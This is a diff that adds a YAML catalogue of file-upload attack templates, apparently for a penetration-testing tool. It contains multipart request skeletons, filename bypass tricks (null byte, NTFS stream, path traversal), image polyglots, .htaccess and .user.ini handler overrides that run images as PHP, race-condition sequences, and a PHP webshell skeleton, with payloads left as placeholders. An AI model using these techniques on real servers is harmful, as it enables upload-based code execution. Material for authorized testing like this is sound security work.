@@ -1,0 +1,1522 @@
+# Built-in request/payload skeleton templates.
+# Every template is text only: placeholders such as {PAYLOAD}, {EXT},
+# {IMAGE_BYTES}, __PARAM__, __VAR__, __FUNC__, __XOR_KEY__ and
+# __B64_CODE__ stay unreplaced. Nothing here is sent or executed.
+# Syntax: JSON-compatible YAML scalars; block scalars are also accepted by the loader.
+templates:
+  - id: "req_multipart_standard"
+    name: "标准 multipart 请求骨架"
+    category: "request"
+    description: "请求行、头部与 part 分隔均为骨架；{PAYLOAD}/{BOUNDARY}/{TARGET_PATH} 保持未替换。"
+    template: "POST {TARGET_PATH} HTTP/1.1\nHost: {TARGET_HOST}\nContent-Type: multipart/form-data; boundary={BOUNDARY}\n\n--{BOUNDARY}\nContent-Disposition: form-data; name=\"file\"; filename=\"{FILENAME}\"\nContent-Type: {CONTENT_TYPE}\n\n{MAGIC}{PAYLOAD}\n--{BOUNDARY}--"
+    parser_scope: ["any"]
+    context_scope: ["multipart"]
+    language_scope: ["any"]
+    assumption_scope: []
+    risk_note: "仅文本骨架；不发送请求、不解析目标地址。"
+    triggers: ["POST {TARGET_PATH}"]
+  - id: "req_multipart_dual_content_type"
+    name: "multipart 双 Content-Type 头"
+    category: "request"
+    description: "同一请求放两个 Content-Type 头，用于对照不同层取首/末值的假设。"
+    template: "POST {TARGET_PATH} HTTP/1.1\nHost: {TARGET_HOST}\nContent-Type: image/jpeg\nContent-Type: application/x-httpd-php\n\n{MAGIC}{PAYLOAD}"
+    parser_scope: ["any"]
+    context_scope: ["multipart"]
+    language_scope: ["any"]
+    assumption_scope: []
+    risk_note: "HTTP 头歧义可能被代理直接拒绝；仅作解析差异提示。"
+    triggers: []
+  - id: "req_multipart_no_content_type"
+    name: "省略 Content-Type 的 part"
+    category: "request"
+    description: "part 不声明 Content-Type，观察服务端默认类型或嗅探行为。"
+    template: "POST {TARGET_PATH} HTTP/1.1\nHost: {TARGET_HOST}\nContent-Type: multipart/form-data; boundary={BOUNDARY}\n\n--{BOUNDARY}\nContent-Disposition: form-data; name=\"file\"; filename=\"{FILENAME}\"\n\n{MAGIC}{PAYLOAD}\n--{BOUNDARY}--"
+    parser_scope: ["any"]
+    context_scope: ["multipart"]
+    language_scope: ["any"]
+    assumption_scope: []
+    risk_note: "多数服务端会按默认类型处理或拒绝；不代表可绕过。"
+    triggers: []
+  - id: "req_multipart_dual_part"
+    name: "multipart 双 part 骨架"
+    category: "request"
+    description: "一个图片 part 与一个额外声明 PHP 的 part 并存，用于逐 part 解析差异说明。"
+    template: "POST {TARGET_PATH} HTTP/1.1\nHost: {TARGET_HOST}\nContent-Type: multipart/form-data; boundary={BOUNDARY}\n\n--{BOUNDARY}\nContent-Disposition: form-data; name=\"file\"; filename=\"{FILENAME}\"\nContent-Type: image/jpeg\n\n{MAGIC}{PAYLOAD}\n--{BOUNDARY}\nContent-Disposition: form-data; name=\"meta\"\nContent-Type: application/x-httpd-php\n\n--{BOUNDARY}--"
+    parser_scope: ["any"]
+    context_scope: ["multipart"]
+    language_scope: ["any"]
+    assumption_scope: []
+    risk_note: "应用是否读取额外 part 未知；不保证解析器采用第二个声明。"
+    triggers: []
+  - id: "req_multipart_boundary_variation"
+    name: "multipart 边界变异骨架"
+    category: "request"
+    description: "自定义 boundary 命名；{TOKEN}/{PAYLOAD}/{FILENAME} 保持未替换。"
+    template: "POST {TARGET_PATH} HTTP/1.1\nHost: {TARGET_HOST}\nContent-Type: multipart/form-data; boundary=\"----uploadBoundary{TOKEN}\"\n\n------uploadBoundary{TOKEN}\nContent-Disposition: form-data; name=\"file\"; filename=\"{FILENAME}\"\nContent-Type: {CONTENT_TYPE}\n\n{MAGIC}{PAYLOAD}\n------uploadBoundary{TOKEN}--"
+    parser_scope: ["any"]
+    context_scope: ["multipart"]
+    language_scope: ["any"]
+    assumption_scope: []
+    risk_note: "边界必须在请求各处完全一致；工具不构造或发送真实请求。"
+    triggers: []
+  - id: "req_multipart_rfc5987_filename"
+    name: "multipart filename*（RFC 5987）"
+    category: "request"
+    description: "filename 与 filename* 并存的骨架，用于观察不同解析器采用哪个文件名。"
+    template: "POST {TARGET_PATH} HTTP/1.1\nHost: {TARGET_HOST}\nContent-Type: multipart/form-data; boundary={BOUNDARY}\n\n--{BOUNDARY}\nContent-Disposition: form-data; name=\"file\"; filename=\"fallback.{EXT}\"; filename*=UTF-8''{FILENAME}\nContent-Type: {CONTENT_TYPE}\n\n{MAGIC}{PAYLOAD}\n--{BOUNDARY}--"
+    parser_scope: ["any"]
+    context_scope: ["multipart"]
+    language_scope: ["any"]
+    assumption_scope: []
+    risk_note: "并非所有上传组件支持 RFC 5987 的 filename*；{FILENAME} 需自行替换。"
+    triggers: []
+  - id: "req_multipart_staged_config"
+    name: "配置 + 图片两阶段 multipart"
+    category: "request"
+    description: "先上传配置骨架再上传图片名文件的请求骨架；所有占位符保持未替换。"
+    template: "POST {TARGET_PATH} HTTP/1.1\nHost: {TARGET_HOST}\nContent-Type: multipart/form-data; boundary={BOUNDARY}\n\n--{BOUNDARY}\nContent-Disposition: form-data; name=\"file\"; filename=\".htaccess\"\nContent-Type: text/plain\n\nAddType application/x-httpd-php .{EXT}\n--{BOUNDARY}\nContent-Disposition: form-data; name=\"file\"; filename=\"shell.{EXT}\"\nContent-Type: image/jpeg\n\n{MAGIC}{PAYLOAD}\n--{BOUNDARY}--"
+    parser_scope: ["apache", "php", "generic"]
+    context_scope: ["multipart"]
+    language_scope: ["any"]
+    assumption_scope: ["apache_only", "htaccess_allowed"]
+    risk_note: "多阶段上传顺序与生效条件需人工在授权环境验证。"
+    triggers: []
+  - id: "req_raw_body"
+    name: "raw HTTP 请求体骨架"
+    category: "request"
+    description: "原始正文上传形态；Content-Length 也保持占位。"
+    template: "POST {TARGET_PATH} HTTP/1.1\nHost: {TARGET_HOST}\nContent-Type: {CONTENT_TYPE}\nContent-Length: {CONTENT_LENGTH}\n\n{MAGIC}{PAYLOAD}"
+    parser_scope: ["any"]
+    context_scope: ["raw"]
+    language_scope: ["any"]
+    assumption_scope: []
+    risk_note: "Content-Length 必须与实际字节一致；本工具不计算也不发送。"
+    triggers: []
+  - id: "req_json_upload"
+    name: "JSON 上传请求骨架"
+    category: "request"
+    description: "把文件名/类型/内容放入 JSON 字段的骨架；字段名因应用而异。"
+    template: "POST {TARGET_PATH} HTTP/1.1\nHost: {TARGET_HOST}\nContent-Type: application/json\n\n{\n  \"filename\": \"{FILENAME}\",\n  \"content_type\": \"{CONTENT_TYPE}\",\n  \"content\": \"{MAGIC}{PAYLOAD}\"\n}"
+    parser_scope: ["any"]
+    context_scope: ["json"]
+    language_scope: ["any"]
+    assumption_scope: []
+    risk_note: "JSON 字符串转义与接口字段由目标决定；本骨架未做真实编码。"
+    triggers: []
+  - id: "req_base64_wrapper"
+    name: "Base64 文本上传骨架"
+    category: "request"
+    description: "正文内用 base64(...) 表示内容承载；{PAYLOAD} 仍未被替换。"
+    template: "POST {TARGET_PATH} HTTP/1.1\nHost: {TARGET_HOST}\nContent-Type: text/plain\n\nfilename={FILENAME}\ncontent_type={CONTENT_TYPE}\ncontent_base64=base64({MAGIC}{PAYLOAD})"
+    parser_scope: ["any"]
+    context_scope: ["base64"]
+    language_scope: ["any"]
+    assumption_scope: []
+    risk_note: "这不是可发送的编码请求，只是说明 base64 字段形态。"
+    triggers: []
+  - id: "ct_tpl_image_jpeg"
+    name: "Content-Type: image/jpeg"
+    category: "content_type"
+    description: "Content-Type 头部骨架；值可由使用者在授权环境替换。"
+    template: "Content-Type: image/jpeg"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["content_type_only"]
+    risk_note: "仅请求头文本；不保证服务端信任该声明。"
+    triggers: []
+  - id: "ct_tpl_image_png"
+    name: "Content-Type: image/png"
+    category: "content_type"
+    description: "Content-Type 头部骨架；值可由使用者在授权环境替换。"
+    template: "Content-Type: image/png"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["content_type_only"]
+    risk_note: "仅请求头文本；不保证服务端信任该声明。"
+    triggers: []
+  - id: "ct_tpl_image_gif"
+    name: "Content-Type: image/gif"
+    category: "content_type"
+    description: "Content-Type 头部骨架；值可由使用者在授权环境替换。"
+    template: "Content-Type: image/gif"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["content_type_only"]
+    risk_note: "仅请求头文本；不保证服务端信任该声明。"
+    triggers: []
+  - id: "ct_tpl_octet_stream"
+    name: "Content-Type: application/octet-stream"
+    category: "content_type"
+    description: "Content-Type 头部骨架；值可由使用者在授权环境替换。"
+    template: "Content-Type: application/octet-stream"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["content_type_only"]
+    risk_note: "仅请求头文本；不保证服务端信任该声明。"
+    triggers: []
+  - id: "ct_tpl_text_plain"
+    name: "Content-Type: text/plain"
+    category: "content_type"
+    description: "Content-Type 头部骨架；值可由使用者在授权环境替换。"
+    template: "Content-Type: text/plain"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["content_type_only"]
+    risk_note: "仅请求头文本；不保证服务端信任该声明。"
+    triggers: []
+  - id: "ct_tpl_multipart_boundary"
+    name: "Content-Type: multipart/form-data; boundary={BOUNDARY}"
+    category: "content_type"
+    description: "Content-Type 头部骨架；值可由使用者在授权环境替换。"
+    template: "Content-Type: multipart/form-data; boundary={BOUNDARY}"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["content_type_only"]
+    risk_note: "仅请求头文本；不保证服务端信任该声明。"
+    triggers: []
+  - id: "ct_tpl_case_whitespace"
+    name: "Content-Type 大小写/空白变体"
+    category: "content_type"
+    description: "大小写混合并带两个尾随空格的骨架，观察是否先规范化。"
+    template: "Content-Type: Image/JPEG  "
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["content_type_only", "waf_regex_content"]
+    risk_note: "尾随空白是否保留取决于客户端/终端；不可据此假定绕过。"
+    triggers: []
+  - id: "ct_tpl_duplicate_headers"
+    name: "两个 Content-Type 头"
+    category: "content_type"
+    description: "同一请求出现两个 Content-Type；用于头歧义对照。"
+    template: "Content-Type: image/jpeg\nContent-Type: application/x-httpd-php"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["content_type_only"]
+    risk_note: "多数 HTTP/1.1 服务器会拒绝或合并重复头；仅作差异提示。"
+    triggers: []
+  - id: "fn_shell_ext"
+    name: "shell.{EXT}"
+    category: "filename"
+    description: "基础文件名模板；{EXT} 保持未替换。"
+    template: "shell.{EXT}"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: []
+    risk_note: "文件名骨架；是否被规范化、拼接或截断取决于上传组件与文件系统。"
+    triggers: []
+  - id: "fn_semicolon"
+    name: "shell.{EXT};.jpg"
+    category: "filename"
+    description: "分号截断形式；IIS/旧解析器差异。"
+    template: "shell.{EXT};.jpg"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["filename_sanitized", "filename_regex_block"]
+    risk_note: "文件名骨架；是否被规范化、拼接或截断取决于上传组件与文件系统。"
+    triggers: []
+  - id: "fn_null_byte"
+    name: "shell.{EXT}%00.jpg"
+    category: "filename"
+    description: "历史空字节截断形式；PHP 5.3.4 之前相关。"
+    template: "shell.{EXT}%00.jpg"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["filename_sanitized", "filename_regex_block"]
+    risk_note: "文件名骨架；是否被规范化、拼接或截断取决于上传组件与文件系统。"
+    triggers: []
+  - id: "fn_ntfs"
+    name: "shell.{EXT}::$DATA"
+    category: "filename"
+    description: "NTFS 数据流形式；仅 Windows/IIS 场景。"
+    template: "shell.{EXT}::$DATA"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["filename_sanitized", "filename_regex_block"]
+    risk_note: "文件名骨架；是否被规范化、拼接或截断取决于上传组件与文件系统。"
+    triggers: []
+  - id: "fn_image_php"
+    name: "shell.jpg.{EXT}"
+    category: "filename"
+    description: "图片名在前、目标扩展名在后。"
+    template: "shell.jpg.{EXT}"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["filename_sanitized", "filename_regex_block"]
+    risk_note: "文件名骨架；是否被规范化、拼接或截断取决于上传组件与文件系统。"
+    triggers: []
+  - id: "fn_trailing_dot"
+    name: "shell.{EXT}."
+    category: "filename"
+    description: "末尾点号；Windows 规范化差异。"
+    template: "shell.{EXT}."
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["filename_sanitized", "filename_regex_block"]
+    risk_note: "文件名骨架；是否被规范化、拼接或截断取决于上传组件与文件系统。"
+    triggers: []
+  - id: "fn_trailing_space"
+    name: "shell.{EXT} "
+    category: "filename"
+    description: "末尾空格的骨架（行末空白可能被编辑器保留或删除）。"
+    template: "shell.{EXT} "
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["filename_sanitized", "filename_regex_block"]
+    risk_note: "文件名骨架；是否被规范化、拼接或截断取决于上传组件与文件系统。"
+    triggers: []
+  - id: "fn_trailing_semicolon"
+    name: "shell.{EXT};"
+    category: "filename"
+    description: "末尾分号；与 ;.jpg 形式对照。"
+    template: "shell.{EXT};"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["filename_sanitized", "filename_regex_block"]
+    risk_note: "文件名骨架；是否被规范化、拼接或截断取决于上传组件与文件系统。"
+    triggers: []
+  - id: "fn_short"
+    name: "s.{EXT}"
+    category: "filename"
+    description: "短文件名模板，配合长度受限场景。"
+    template: "s.{EXT}"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["filename_sanitized", "filename_regex_block"]
+    risk_note: "文件名骨架；是否被规范化、拼接或截断取决于上传组件与文件系统。"
+    triggers: []
+  - id: "fn_unicode_dot"
+    name: "shell.{EXT}．"
+    category: "filename"
+    description: "末尾全角点 U+FF0E，观察 Unicode 归一化顺序。"
+    template: "shell.{EXT}．"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["filename_sanitized", "filename_regex_block"]
+    risk_note: "文件名骨架；是否被规范化、拼接或截断取决于上传组件与文件系统。"
+    triggers: []
+  - id: "fn_relative_encoded"
+    name: "..%2F..%2Fshell.{EXT}"
+    category: "filename"
+    description: "URL 编码的相对路径形式。"
+    template: "..%2F..%2Fshell.{EXT}"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["filename_sanitized", "filename_regex_block"]
+    risk_note: "文件名骨架；是否被规范化、拼接或截断取决于上传组件与文件系统。"
+    triggers: []
+  - id: "fn_absolute"
+    name: "/var/www/html/shell.{EXT}"
+    category: "filename"
+    description: "绝对路径骨架；示例目录需按实际环境替换。"
+    template: "/var/www/html/shell.{EXT}"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: []
+    risk_note: "文件名骨架；是否被规范化、拼接或截断取决于上传组件与文件系统。"
+    triggers: []
+  - id: "fn_long_prefix"
+    name: "超长前缀 + shell.{EXT}"
+    category: "filename"
+    description: "{LONG_PREFIX} 由使用者替换为超长字符串（例如 240 个 A），观察文件名截断。"
+    template: "{LONG_PREFIX}shell.{EXT}"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["length_limit"]
+    risk_note: "超长名可能直接被拒绝；仅作截断差异提示。"
+    triggers: []
+  - id: "magic_tpl_gif"
+    name: "GIF89a 前缀"
+    category: "magic"
+    description: "GIF 签名 + {PAYLOAD}。"
+    template: "GIF89a{PAYLOAD}"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["magic_bytes_check", "magic_and_ext_check"]
+    risk_note: "魔术字节骨架不构成合法图片/归档文件；不生成真实二进制数据。"
+    triggers: []
+  - id: "magic_tpl_jpeg"
+    name: "JPEG 前缀"
+    category: "magic"
+    description: "JPEG/JFIF 魔数转义文本 + {PAYLOAD}。"
+    template: "\\xFF\\xD8\\xFF\\xE0{PAYLOAD}"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["magic_bytes_check", "magic_and_ext_check"]
+    risk_note: "魔术字节骨架不构成合法图片/归档文件；不生成真实二进制数据。"
+    triggers: []
+  - id: "magic_tpl_png"
+    name: "PNG 前缀"
+    category: "magic"
+    description: "PNG 签名转义文本 + {PAYLOAD}。"
+    template: "\\x89PNG\\r\\n\\x1a\\n{PAYLOAD}"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["magic_bytes_check", "magic_and_ext_check"]
+    risk_note: "魔术字节骨架不构成合法图片/归档文件；不生成真实二进制数据。"
+    triggers: []
+  - id: "magic_tpl_pdf"
+    name: "PDF 前缀"
+    category: "magic"
+    description: "PDF 文本头 + {PAYLOAD}。"
+    template: "%PDF-1.4{PAYLOAD}"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["magic_bytes_check", "magic_and_ext_check"]
+    risk_note: "魔术字节骨架不构成合法图片/归档文件；不生成真实二进制数据。"
+    triggers: []
+  - id: "magic_tpl_bmp"
+    name: "BMP 前缀"
+    category: "magic"
+    description: "BMP 两字节头 + {PAYLOAD}。"
+    template: "BM{PAYLOAD}"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["magic_bytes_check", "magic_and_ext_check"]
+    risk_note: "魔术字节骨架不构成合法图片/归档文件；不生成真实二进制数据。"
+    triggers: []
+  - id: "magic_tpl_zip"
+    name: "ZIP 前缀"
+    category: "magic"
+    description: "ZIP 本地文件头签名 + {PAYLOAD}。"
+    template: "PK\\x03\\x04{PAYLOAD}"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["magic_bytes_check", "magic_and_ext_check"]
+    risk_note: "魔术字节骨架不构成合法图片/归档文件；不生成真实二进制数据。"
+    triggers: []
+  - id: "magic_tpl_zero_width"
+    name: "零宽字符前缀"
+    category: "magic"
+    description: "UTF-8 零宽字符的转义骨架；非经典魔数。"
+    template: "\\xE2\\x80\\x8B{PAYLOAD}"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["magic_bytes_check", "magic_and_ext_check"]
+    risk_note: "魔术字节骨架不构成合法图片/归档文件；不生成真实二进制数据。"
+    triggers: []
+  - id: "poly_tpl_gif_short"
+    name: "GIF89a + PHP 短标签"
+    category: "polyglot"
+    description: "图片头 + 短标签轮廓；短标签依赖 short_open_tag。"
+    template: "GIF89a<?={PAYLOAD}?>"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_whitelist_image", "magic_and_ext_check"]
+    risk_note: "图片马只生成字符串骨架；不生成真实图片、不保证解析或执行；二次渲染可能清除附着数据。"
+    triggers: []
+  - id: "poly_tpl_gif_comment"
+    name: "GIF89a + 注释位"
+    category: "polyglot"
+    description: "GIF 头 + 注释位占位。"
+    template: "GIF89a/*{PAYLOAD}*/"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_whitelist_image", "waf_regex_content"]
+    risk_note: "图片马只生成字符串骨架；不生成真实图片、不保证解析或执行；二次渲染可能清除附着数据。"
+    triggers: []
+  - id: "poly_tpl_jpeg_exif"
+    name: "JPEG + EXIF Comment"
+    category: "polyglot"
+    description: "JPEG 头 + EXIF Comment 标记。"
+    template: "\\xFF\\xD8\\xFF\\xE0[EXIF Comment]{PAYLOAD}[/EXIF Comment]"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_whitelist_image", "image_rerender"]
+    risk_note: "图片马只生成字符串骨架；不生成真实图片、不保证解析或执行；二次渲染可能清除附着数据。"
+    triggers: []
+  - id: "poly_tpl_png_text"
+    name: "PNG + tEXt chunk"
+    category: "polyglot"
+    description: "PNG 头 + tEXt 文本块标记。"
+    template: "\\x89PNG\\r\\n\\x1a\\n[tEXt chunk]{PAYLOAD}[/tEXt chunk]"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_whitelist_image", "image_rerender"]
+    risk_note: "图片马只生成字符串骨架；不生成真实图片、不保证解析或执行；二次渲染可能清除附着数据。"
+    triggers: []
+  - id: "poly_tpl_png_lsb"
+    name: "PNG + 像素 LSB 标记"
+    category: "polyglot"
+    description: "像素低位承载位标记；不生成图片。"
+    template: "\\x89PNG\\r\\n\\x1a\\n[PNG pixel LSB carrier]{PAYLOAD}"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["image_rerender"]
+    risk_note: "图片马只生成字符串骨架；不生成真实图片、不保证解析或执行；二次渲染可能清除附着数据。"
+    triggers: []
+  - id: "poly_tpl_svg_script"
+    name: "SVG 内嵌骨架"
+    category: "polyglot"
+    description: "SVG 文本骨架；{PAYLOAD} 保持未替换。"
+    template: "<svg xmlns=\"http://www.w3.org/2000/svg\">{PAYLOAD}</svg>"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["ext_whitelist_image", "image_rerender"]
+    risk_note: "图片马只生成字符串骨架；不生成真实图片、不保证解析或执行；二次渲染可能清除附着数据。"
+    triggers: []
+  - id: "poly_tpl_html_disguise"
+    name: "图片头 + HTML 骨架"
+    category: "polyglot"
+    description: "图片头与 HTML 标签并存的嗅探差异骨架。"
+    template: "\\xFF\\xD8\\xFF\\xE0<html><body><script>/*{PAYLOAD}*/</script></body></html>"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["nosniff_enabled", "image_rerender"]
+    risk_note: "图片马只生成字符串骨架；不生成真实图片、不保证解析或执行；二次渲染可能清除附着数据。"
+    triggers: []
+  - id: "cfg_tpl_htaccess_addtype"
+    name: ".htaccess AddType"
+    category: "config"
+    description: "AddType 配置骨架，{EXT} 和后续占位符保持未替换。"
+    template: "AddType application/x-httpd-php .{EXT}\n# 可选：AddHandler application/x-httpd-php .{EXT}"
+    parser_scope: ["apache", "php", "generic"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["apache_only", "htaccess_allowed"]
+    risk_note: ".htaccess 生效依赖 AllowOverride 与目录策略；不包含真实载荷路径，不自动写入任何文件。"
+    triggers: ["AddType", "AddHandler"]
+  - id: "cfg_tpl_htaccess_sethandler"
+    name: ".htaccess SetHandler"
+    category: "config"
+    description: "FilesMatch + SetHandler 骨架；扩展名由使用者在授权环境自行修改。"
+    template: "<FilesMatch \"\\.(jpg|png|gif)$\">\n  SetHandler application/x-httpd-php\n</FilesMatch>"
+    parser_scope: ["apache", "php", "generic"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["apache_only", "htaccess_allowed"]
+    risk_note: "SetHandler 可能覆盖同目录多个文件的处理器；仅配置骨架。"
+    triggers: []
+  - id: "cfg_tpl_htaccess_prepend"
+    name: ".htaccess php_value auto_prepend_file"
+    category: "config"
+    description: "auto_prepend_file 配置骨架，路径保持 {TARGET_PATH}。"
+    template: "php_value auto_prepend_file {TARGET_PATH}"
+    parser_scope: ["apache", "php", "generic"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["apache_only", "htaccess_allowed", "php_fpm_strict"]
+    risk_note: "php_value 仅在部分 Apache PHP 集成/FPM 配置中可用；现代环境常禁用。"
+    triggers: []
+  - id: "cfg_tpl_htaccess_combo"
+    name: ".htaccess 多行组合"
+    category: "config"
+    description: "AddType 与 auto_prepend_file 两行骨架；占位符保持未替换。"
+    template: "AddType application/x-httpd-php .{EXT}\nphp_value auto_prepend_file {TARGET_PATH}"
+    parser_scope: ["apache", "php", "generic"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["apache_only", "htaccess_allowed"]
+    risk_note: "多条指令叠加更难验证；只作为配置骨架，不保证被加载。"
+    triggers: []
+  - id: "cfg_tpl_user_ini"
+    name: ".user.ini auto_prepend_file"
+    category: "config"
+    description: "user_ini.filename 与 auto_prepend_file 的骨架；路径保持占位。"
+    template: "auto_prepend_file={TARGET_PATH}"
+    parser_scope: ["php_fpm", "php", "generic"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: ["php_fpm_strict", "user_ini_allowed"]
+    risk_note: ".user.ini 仅在允许 user_ini 的 CGI/FastCGI SAPI 中生效；不自动写入。"
+    triggers: []
+  - id: "cfg_tpl_web_config"
+    name: "web.config handlers"
+    category: "config"
+    description: "IIS web.config handlers 配置骨架；scriptProcessor 保持占位。"
+    template: "<configuration>\n  <system.webServer>\n    <handlers>\n      <add name=\"jpg-handler\" path=\"*.jpg\" verb=\"*\" modules=\"FastCgiModule\" scriptProcessor=\"{TARGET_PATH}\" />\n    </handlers>\n  </system.webServer>\n</configuration>"
+    parser_scope: ["iis", "generic"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["iis_only"]
+    risk_note: "需要服务器允许上传目录 web.config 生效；handler 模块名与路径因环境而异。"
+    triggers: []
+  - id: "cfg_tpl_nginx_probe"
+    name: "Nginx location 探测骨架"
+    category: "config"
+    description: "用于对照 fastcgi_split_path_info/PATH_INFO 的 Nginx location 文本骨架。"
+    template: "# 仅作知识参考：Nginx 不读取上传目录中的 .conf\nlocation ~ ^/upload/(.+[.](jpg|png|gif))(/.*)?$ {\n    try_files $uri =404;\n}"
+    parser_scope: ["nginx", "generic"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["nginx_only"]
+    risk_note: "Nginx 配置不能靠上传 .conf 生效；该模板仅用于解析差异说明。"
+    triggers: []
+  - id: "race_tpl_full_sequence"
+    name: "完整竞争条件操作序列"
+    category: "race"
+    description: "上传 → 临时路径 → 清理前访问；仅文本序列。"
+    template: "# 竞争条件操作序列骨架（仅人工验证，不自动执行、不生成并发脚本）\n1. 上传到 {UPLOAD_PATH}，记录返回的临时路径 {TEMP_PATH}。\n2. 在清理前访问 {REQUEST_URL}，人工记录响应。\n3. 对比重复上传/访问的结果差异；在授权环境中确认时间窗口。"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["race_possible"]
+    risk_note: "竞争条件需人工在授权环境中验证；本工具不生成并发工具、不自动执行。"
+    triggers: []
+  - id: "race_tpl_tmpdir"
+    name: "upload_tmp_dir 竞争序列"
+    category: "race"
+    description: "围绕可预测临时路径的人工验证序列。"
+    template: "1. 确认 upload_tmp_dir 下临时名是否可预测：{TMP_DIR}/{UPLOAD_NAME}。\n2. 上传后在其被清理前访问 {REQUEST_URL}。\n3. 人工比对响应与服务器清理时序。"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["race_possible", "php_fpm_strict"]
+    risk_note: "竞争条件需人工在授权环境中验证；不提供并发脚本或定时器。"
+    triggers: []
+  - id: "race_tpl_htaccess_swap"
+    name: ".htaccess 替换竞争序列"
+    category: "race"
+    description: "配置替换/窗口场景的操作序列；不生成脚本。"
+    template: "1. 在授权的可写目录上传 .htaccess 配置骨架。\n2. 上传目标图片名文件，观察处理器是否变化。\n3. 在清理/替换窗口内访问 {REQUEST_URL} 并人工记录差异。"
+    parser_scope: ["apache", "php", "generic"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["race_possible", "htaccess_allowed"]
+    risk_note: "竞争条件需人工在授权环境中验证；.htaccess 生效还受 AllowOverride 限制。"
+    triggers: []
+  - id: "race_tpl_concurrent"
+    name: "上传与访问并发序列"
+    category: "race"
+    description: "只描述人工并发验证顺序。"
+    template: "1. 人工安排上传 A → {UPLOAD_PATH} 与访问 B → {REQUEST_URL} 两个授权操作。\n2. 记录时间顺序与每次响应。\n3. 重复以确认可复现的时间窗口；工具不构造并发请求。"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["race_possible"]
+    risk_note: "竞争条件需人工在授权环境中验证；本工具不生成并发请求或脚本。"
+    triggers: []
+  - id: "race_tpl_before_delete"
+    name: "删除前访问序列"
+    category: "race"
+    description: "删除前访问窗口的人工序列。"
+    template: "1. 上传到 {UPLOAD_PATH} 并取得临时引用 {TEMP_PATH}。\n2. 在其被删除前访问 {REQUEST_URL}。\n3. 人工确认响应是否来自临时文件以及是否可复现。"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["any"]
+    assumption_scope: ["race_possible"]
+    risk_note: "竞争条件需人工在授权环境中验证；不自动访问任何 URL。"
+    triggers: []
+  - id: "ws_php_get_basic"
+    name: "PHP GET 基础骨架"
+    category: "webshell"
+    description: "PHP 接收参数 → 变量 → 函数调用的骨架。"
+    template: "<?php $__VAR__=$_GET['__PARAM__']; __FUNC__($__VAR__); ?>"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: []
